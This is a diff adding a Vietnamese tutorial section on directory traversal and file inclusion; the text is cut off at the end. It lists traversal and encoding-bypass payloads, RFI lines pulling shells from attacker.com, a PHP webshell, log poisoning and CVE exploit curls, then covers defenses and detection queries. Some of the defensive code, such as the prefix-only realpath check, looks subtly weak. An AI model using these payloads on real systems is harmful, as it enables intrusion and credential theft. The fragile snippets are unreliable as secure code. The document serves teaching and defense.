@@ -1,0 +1,596 @@
+Tấn công Directory Traversal và Path Traversal - Phiên bản mở rộng
+2.3.1. Giới thiệu tổng quan về Directory Traversal
+Directory Traversal (còn được gọi là Path Traversal hoặc File Path Manipulation) là một lỗ hổng bảo mật web nghiêm trọng cho phép kẻ tấn công truy cập vào các tệp và thư mục nằm ngoài phạm vi được phép của ứng dụng web. Lỗ hổng này phát sinh từ việc ứng dụng web không xác thực hoặc lọc đầy đủ các tham số đầu vào từ người dùng, đặc biệt là các tham số liên quan đến đường dẫn tệp 
+Acunetix
++1
+.
+
+Định nghĩa kỹ thuật:
+
+Directory Traversal khai thác việc xử lý không an toàn các tham chiếu tệp trong ứng dụng web, cho phép kẻ tấn công "thoát khỏi" thư mục gốc (web root) và truy cập vào các phần khác của hệ thống tệp. Điều này có thể dẫn đến việc truy cập trái phép vào các tệp cấu hình hệ thống, thông tin đăng nhập, mã nguồn ứng dụng, hoặc thậm chí thực thi mã từ xa 
+helpcenter.trendmicro.com
++1
+.
+
+Tầm quan trọng trong bối cảnh 2025:
+
+Năm 2025, với sự phát triển mạnh mẽ của cloud computing, microservices và containerization, Directory Traversal đã trở thành một vector tấn công được quan tâm đặc biệt. Các ứng dụng hiện đại thường xử lý nhiều loại tệp khác nhau và tích hợp với các dịch vụ bên ngoài, tạo ra nhiều cơ hội hơn cho các cuộc tấn công này.
+
+2.3.2. Cơ chế hoạt động chi tiết
+2.3.2.1. Nguyên lý cơ bản
+Cuộc tấn công Directory Traversal dựa trên việc thao túng các chuỗi đường dẫn để "di chuyển" lên các thư mục cha trong cây thư mục hệ thống. Kỹ thuật này sử dụng các ký tự đặc biệt và chuỗi có ý nghĩa trong hệ thống tệp:
+
+Các ký tự và chuỗi quan trọng:
+
+../ (Unix/Linux) hoặc ..\ (Windows): Di chuyển lên một cấp thư mục cha
+/ (Unix/Linux) hoặc \ (Windows): Phân cách thư mục
+. : Thư mục hiện tại
+.. : Thư mục cha
+2.3.2.2. Payload patterns phổ biến
+a) Basic Traversal Patterns:
+
+bash
+# Linux/Unix systems
+../../../etc/passwd
+../../../../var/log/apache/access.log
+../../../../../root/.ssh/id_rsa
+
+# Windows systems
+..\..\..\windows\system32\drivers\etc\hosts
+..\..\..\..\windows\win.ini
+..\..\..\boot.ini
+b) Mixed Separator Attacks:
+
+bash
+..\/..\/..\/etc/passwd
+..\/..\/..\windows\system32\config\sam
+c) Nested Traversal:
+
+bash
+....//....//....//etc/passwd
+....\\....\\....\\windows\\system32\\config\\sam
+2.3.2.3. Ví dụ thực tế chi tiết
+Kịch bản 1: File Download Vulnerability
+
+php
+// Vulnerable code
+<?php
+$file = $_GET['file'];
+$filepath = "/var/www/files/" . $file;
+readfile($filepath);
+?>
+URL tấn công:
+
+http://vulnerable-site.com/download.php?file=../../../etc/passwd
+Kết quả: Kẻ tấn công có thể đọc file /etc/passwd thay vì các file trong thư mục /var/www/files/.
+
+Kịch bản 2: Image Display Function
+
+java
+// Vulnerable Java code
+String fileName = request.getParameter("image");
+File file = new File("/webapp/images/" + fileName);
+// Process and display image
+URL tấn công:
+
+http://example.com/showImage?image=../../../../etc/shadow
+2.3.3. Các kỹ thuật bypass và evasion nâng cao
+2.3.3.1. Encoding Techniques
+a) URL Encoding (Percent Encoding):
+
+bash
+# Basic encoding
+../../../etc/passwd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+
+# Double encoding
+%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd
+
+# Mixed encoding
+%2e%2e/etc/passwd
+..%2fetc%2fpasswd
+b) Unicode Encoding:
+
+bash
+# Unicode representations of ../
+%c0%ae%c0%ae%c0%af
+%c1%9c
+\u002e\u002e\u002f
+
+# UTF-8 overlong encoding
+%c0%ae%c0%ae%c0%af
+%e0%80%ae%e0%80%ae%e0%80%af
+c) HTML Entity Encoding:
+
+bash
+# HTML entities
+&period;&period;&sol;
+&#46;&#46;&#47;
+&#x2E;&#x2E;&#x2F;
+2.3.3.2. Filter Evasion Techniques
+a) Null Byte Injection (Legacy):
+
+bash
+# Append null byte to bypass extension filters
+../../../etc/passwd%00.jpg
+../../../etc/passwd%00.png
+b) Double Encoding:
+
+bash
+# Encode the % character itself
+%252e%252e%252f
+%25252e%25252e%25252f
+c) Case Sensitivity Bypass:
+
+bash
+# Mixed case (Windows systems)
+..\..\..\Windows\System32\Config\SAM
+..\..\..\WINDOWS\system32\config\sam
+d) Directory Separator Confusion:
+
+bash
+# Mixed separators
+../../../etc\passwd
+..\../../../etc/passwd
+..////..////etc////passwd
+
+2.3.3.3. Advanced Bypass Techniques
+a) Recursive Filter Bypass:
+
+bash
+# If filters remove "../" recursively
+....//....//etc/passwd
+..../..../etc/passwd
+....\....\etc\passwd
+b) Base64 Encoding:
+
+bash
+# Base64 encode the entire path
+Li4vLi4vLi4vZXRjL3Bhc3N3ZA==  # ../../../etc/passwd
+
+# Partial Base64 encoding
+../../../ZXRjL3Bhc3N3ZA==      # etc/passwd
+c) Path Canonicalization Attacks:
+
+bash
+# Using symbolic links
+/var/www/files/../../../etc/passwd
+/var/www/files/./../../etc/passwd
+
+
+
+2.3.4. File Inclusion Vulnerabilities (LFI/RFI)
+2.3.4.1. Local File Inclusion (LFI)
+Local File Inclusion là một biến thể của Directory Traversal khi ứng dụng include hoặc require các file dựa trên input của người dùng.
+
+Ví dụ vulnerable code:
+
+php
+<?php
+$page = $_GET['page'];
+include($page . '.php');
+?>
+LFI Payloads:
+
+bash
+# Basic LFI
+?page=../../../etc/passwd
+
+# Null byte injection
+?page=../../../etc/passwd%00
+
+# PHP wrapper exploitation
+?page=php://filter/convert.base64-encode/resource=config.php
+?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+
+
+# Log poisoning
+?page=../../../var/log/apache2/access.log
+2.3.4.2. Remote File Inclusion (RFI)
+RFI cho phép include các file từ server remote, thường dẫn đến Remote Code Execution.
+
+RFI Payloads:
+
+bash
+# Basic RFI
+?page=http://attacker.com/shell.txt
+
+# FTP RFI
+?page=ftp://attacker.com/shell.txt
+
+# Data URI RFI
+?page=data://text/plain,<?php system($_GET['cmd']); ?>
+2.3.4.3. PHP Wrapper Exploitation
+a) php://filter wrapper:
+
+bash
+# Read source code
+php://filter/read=convert.base64-encode/resource=config.php
+
+# Convert formats
+php://filter/convert.iconv.utf-8.utf-16/resource=admin.php
+b) php://input wrapper:
+
+bash
+# POST data execution
+POST /vulnerable.php?page=php://input
+Content-Type: application/x-www-form-urlencoded
+
+<?php system($_GET['cmd']); ?>
+c) zip:// and phar:// wrappers:
+
+bash
+# Zip wrapper
+zip://shell.zip#shell.php
+
+# Phar wrapper
+phar://shell.phar/shell.php
+2.3.5. Tác động và hậu quả
+2.3.5.1. Information Disclosure
+a) System Information:
+
+bash
+# Linux/Unix targets
+/etc/passwd          # User accounts
+/etc/shadow          # Password hashes
+/etc/group           # Group information
+/etc/hosts           # Host mapping
+/proc/version        # Kernel version
+/proc/cpuinfo        # CPU information
+/proc/meminfo        # Memory information
+b) Application Configuration:
+
+bash
+# Common config files
+/var/www/html/.htaccess
+/var/www/html/config.php
+/var/www/html/wp-config.php
+/etc/apache2/apache2.conf
+/etc/nginx/nginx.conf
+c) Log Files:
+
+bash
+# Common log locations
+/var/log/apache2/access.log
+/var/log/apache2/error.log
+/var/log/nginx/access.log
+/var/log/auth.log
+/var/log/syslog
+2.3.5.2. Code Execution
+a) Log Poisoning:
+
+bash
+# Poison Apache access log
+curl "http://target.com/" -H "User-Agent: <?php system(\$_GET['cmd']); ?>"
+
+# Then include the log
+http://target.com/vulnerable.php?file=../../../var/log/apache2/access.log&cmd=id
+b) SSH Key Extraction:
+
+bash
+# Extract private keys
+../../../root/.ssh/id_rsa
+../../../home/user/.ssh/id_rsa
+../../../home/admin/.ssh/authorized_keys
+2.3.5.3. Privilege Escalation
+a) Configuration Files Access:
+
+bash
+# Database credentials
+../../../var/www/html/config.php
+../../../etc/mysql/my.cnf
+
+# Service configurations
+../../../etc/ssh/sshd_config
+../../../etc/sudoers
+2.3.6. Detection và Testing Methods
+2.3.6.1. Manual Testing Approach
+a) Systematic Testing:
+
+bash
+# Test different depths
+?file=../config.php
+?file=../../config.php
+?file=../../../config.php
+?file=../../../../config.php
+	
+# Test different targets
+?file=../../../etc/passwd
+?file=../../../windows/win.ini
+?file=../../../boot.ini
+b) Response Analysis:
+
+bash
+# Look for indicators
+- File content in response
+- Error messages revealing paths
+- Different response times
+- Different HTTP status codes
+
+2.3.6.2. Automated Testing Tools
+a) Burp Suite Extensions:
+
+- Directory Traversal Check
+- LFI Scanner
+- File Path Traversal
+b) Command Line Tools:
+
+bash
+# DotDotPwn
+dotdotpwn.pl -m http -h target.com -M GET -o unix
+
+# LFISuite
+python lfisuite.py -u "http://target.com/page.php?file="
+
+# Fimap
+python fimap.py -u "http://target.com/vulnerable.php?page="
+c) Custom Scripts:
+
+python
+	import requests
+
+	payloads = [
+		"../../../etc/passwd",
+		"../../../../etc/passwd",
+		"../../../../../etc/passwd",
+		"..\\..\\..\\windows\\win.ini",
+		"..\\..\\..\\..\\windows\\win.ini"
+	]
+
+	for payload in payloads:
+		url = f"http://target.com/vulnerable.php?file={payload}"
+		response = requests.get(url)
+		
+		if "root:" in response.text or "[extensions]" in response.text:
+			print(f"Vulnerable payload: {payload}")
+2.3.7. Biện pháp phòng chống toàn diện
+2.3.7.1. Input Validation và Sanitization
+a) Whitelist Approach:
+
+php
+<?php
+// Only allow alphanumeric characters and dots
+$allowed_pattern = '/^[a-zA-Z0-9._-]+$/';
+if (!preg_match($allowed_pattern, $filename)) {
+    die('Invalid filename format');
+}
+
+// Additional length check
+if (strlen($filename) > 255) {
+    die('Filename too long');
+}
+?>
+b) Blacklist Filtering (Less Secure):
+
+php
+<?php
+$dangerous_patterns = [
+    '../', '..\\', '..%2f', '..%5c',
+    '%2e%2e%2f', '%2e%2e%5c',
+    'etc/passwd', 'windows/win.ini'
+];
+
+foreach ($dangerous_patterns as $pattern) {
+    if (stripos($filename, $pattern) !== false) {
+        die('Dangerous pattern detected');
+    }
+}
+?>
+2.3.7.2. Path Canonicalization
+a) PHP Implementation:
+
+php
+<?php
+function secure_file_access($base_dir, $user_file) {
+    // Resolve absolute path
+    $abs_base = realpath($base_dir);
+    $abs_user = realpath($base_dir . '/' . $user_file);
+    
+    // Check if user path is within base directory
+    if (strpos($abs_user, $abs_base) !== 0) {
+        throw new Exception('Directory traversal detected');
+    }
+    
+    return $abs_user;
+}
+
+try {
+    $safe_path = secure_file_access('/var/www/files', $_GET['file']);
+    readfile($safe_path);
+} catch (Exception $e) {
+    http_response_code(403);
+    echo "Access denied";
+}
+?>
+b) Java Implementation:
+
+java
+import java.io.File;
+import java.io.IOException;
+
+public class SecureFileAccess {
+    private static final String BASE_DIR = "/var/www/files";
+    
+    public static File getSecureFile(String userPath) throws IOException {
+        File baseDir = new File(BASE_DIR).getCanonicalFile();
+        File userFile = new File(baseDir, userPath).getCanonicalFile();
+        
+        if (!userFile.getPath().startsWith(baseDir.getPath())) {
+            throw new SecurityException("Directory traversal detected");
+        }
+        
+        return userFile;
+    }
+}
+2.3.7.3. Chroot Jail và Sandboxing
+a) Linux Chroot:
+
+bash
+# Create chroot environment
+mkdir /var/chroot/webapp
+cp -r /var/www/files/* /var/chroot/webapp/
+
+# Run application in chroot
+chroot /var/chroot/webapp /bin/bash
+b) Docker Containerization:
+
+dockerfile
+FROM nginx:alpine
+COPY files/ /usr/share/nginx/html/files/
+RUN chmod -R 644 /usr/share/nginx/html/files/
+USER nginx
+2.3.7.4. Web Server Configuration
+a) Apache .htaccess:
+
+apache
+# Deny access to sensitive files
+<Files ~ "^\.(htaccess|htpasswd|ini|log|sh|inc|bak)$">
+    Order allow,deny
+    Deny from all
+</Files>
+
+# Disable directory browsing
+Options -Indexes
+
+# Restrict file access to specific directory
+<Directory /var/www/html/uploads>
+    Options -ExecCGI
+    AddHandler cgi-script .php .pl .py .jsp .asp .sh .cgi
+</Directory>
+b) Nginx Configuration:
+
+nginx
+server {
+    listen 80;
+    server_name example.com;
+    
+    # Deny access to sensitive files
+    location ~ /\.(ht|git|svn) {
+        deny all;
+        return 404;
+    }
+    
+    # Restrict file upload directory
+    location /uploads/ {
+        location ~ \.php$ {
+            deny all;
+            return 404;
+        }
+    }
+    
+    # Disable server signature
+    server_tokens off;
+}
+2.3.7.5. Application-Level Security
+a) File Mapping Approach:
+
+php
+<?php
+// Safe file mapping
+$allowed_files = [
+    'report1' => '/var/www/reports/monthly_report.pdf',
+    'report2' => '/var/www/reports/quarterly_report.pdf',
+    'manual' => '/var/www/docs/user_manual.pdf'
+];
+
+$file_id = $_GET['file'];
+if (!isset($allowed_files[$file_id])) {
+    http_response_code(404);
+    die('File not found');
+}
+
+$filepath = $allowed_files[$file_id];
+if (file_exists($filepath)) {
+    readfile($filepath);
+} else {
+    http_response_code(404);
+    die('File not found');
+}
+?>
+b) Database-Based File Management:
+
+sql
+CREATE TABLE allowed_files (
+    id INT PRIMARY KEY AUTO_INCREMENT,
+    file_key VARCHAR(50) UNIQUE,
+    file_path VARCHAR(255),
+    file_type VARCHAR(50),
+    created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
+);
+
+INSERT INTO allowed_files (file_key, file_path, file_type) VALUES
+('doc1', '/var/www/files/document1.pdf', 'application/pdf'),
+('img1', '/var/www/images/image1.jpg', 'image/jpeg');
+2.3.8. Monitoring và Incident Response
+2.3.8.1. Log Monitoring
+a) Apache Log Analysis:
+
+bash
+# Monitor for traversal attempts
+grep -i "\.\./\|%2e%2e%2f\|%252e" /var/log/apache2/access.log
+
+# Real-time monitoring with tail
+tail -f /var/log/apache2/access.log | grep -i "\.\./"
+b) Nginx Log Analysis:
+
+bash
+# Search for suspicious patterns
+awk '$7 ~ /\.\.\/|%2e%2e%2f/ {print $0}' /var/log/nginx/access.log
+
+# Count traversal attempts by IP
+awk '$7 ~ /\.\.\//{print $1}' /var/log/nginx/access.log | sort | uniq -c | sort -nr
+2.3.8.2. SIEM Integration
+a) Splunk Query:
+
+splunk
+index=web_logs (url="*../*" OR url="*%2e%2e%2f*" OR url="*%252e*") 
+| stats count by src_ip, url 
+| sort -count
+b) ELK Stack Query:
+
+json
+{
+  "query": {
+    "bool": {
+      "should": [
+        {"wildcard": {"request": "*../*"}},
+        {"wildcard": {"request": "*%2e%2e%2f*"}},
+        {"wildcard": {"request": "*%252e*"}}
+      ]
+    }
+  }
+}
+2.3.9. Case Studies và Real-World Examples
+2.3.9.1. CVE-2019-5418 (Rails Path Traversal)
+Vulnerability Details:
+
+Affected: Ruby on Rails versions < 4.2.11.1, 5.0.x < 5.0.7.2, 5.1.x < 5.1.6.2, 5.2.x < 5.2.2.1, 6.0.0.beta1
+Impact: Arbitrary file reading
+Exploit:
+
+bash
+curl -H "Accept: ../../../../../../../../etc/passwd{{" http://vulnerable-rails-app.com/
+2.3.9.2. CVE-2021-41773 (Apache HTTP Server Path Traversal)
+Vulnerability Details:
+
+Affected: Apache HTTP Server 2.4.49
+Impact: Path traversal and remote code execution
+Exploit:
+
+bash
+curl http://vulnerable-apache.com/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd
+2.3.10. Kết luận về Directory Traversal
+Directory Traversal vẫn là một trong những lỗ hổng bảo mật nghiêm trọng nhất trong các ứng dụng web. Với sự phát triển của công nghệ và các phương thức bypass ngày càng tinh vi, việc triển khai các biện pháp phòng chống đa lớp là vô cùng quan trọng.
+
+Các điểm chính cần nhớ:
+
+1.
+Defense in Depth: Sử dụng nhiều lớp bảo vệ thay vì dựa vào một biện pháp duy nhất
+2.
+Input Validation: Luôn validate và sanitize user input
+3.
+Principle of Least Privilege: Chỉ cấp quyền tối thiểu cần thiết
+4.
+Regular Updates: Cập nhật thường xuyên các framework và thư viện
+5.
+Security Testing: Thực hiện penetration testing và code review định kỳ
+Năm 2025, với sự phát triển của AI và machine learning, chúng ta cũng có thể kỳ vọng vào các công cụ phát hiện và ngăn chặn tự động các cuộc tấn công Directory Traversal một cách hiệu
